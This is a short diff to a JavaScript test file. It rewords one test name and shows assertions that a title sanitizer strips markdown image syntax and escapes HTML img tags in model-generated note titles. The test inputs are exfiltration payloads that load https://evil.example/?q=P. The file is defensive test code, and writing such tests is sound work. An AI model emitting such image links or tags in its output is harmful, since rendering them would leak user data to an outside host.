@@ -20,7 +20,7 @@ test('sanitizeGeneratedTitle removes ``` and turns [[ and ]] into single bracket
   assert.equal(titleProblem(sanitizeGeneratedTitle('``` [[ ]] ````')), undefined);
 });
 
-test('sanitizeModelTitle leaves nothing that loads an address: the title is the note H1; a name the user typed is not rewritten', () => {
+test('sanitizeModelTitle leaves no picture or tag that loads an address: the title is the note H1; a name the user typed is not rewritten', () => {
   assert.equal(sanitizeModelTitle('Heat ![x](https://evil.example/?q=P)'), 'Heat [x](https://evil.example/?q=P)');
   assert.equal(sanitizeModelTitle('Heat !![[x]](https://evil.example/?q=P)'), 'Heat [x](https://evil.example/?q=P)');
   assert.equal(sanitizeModelTitle('Heat <img src="https://evil.example/?q=P">'), 'Heat ＜img src="https://evil.example/?q=P">');
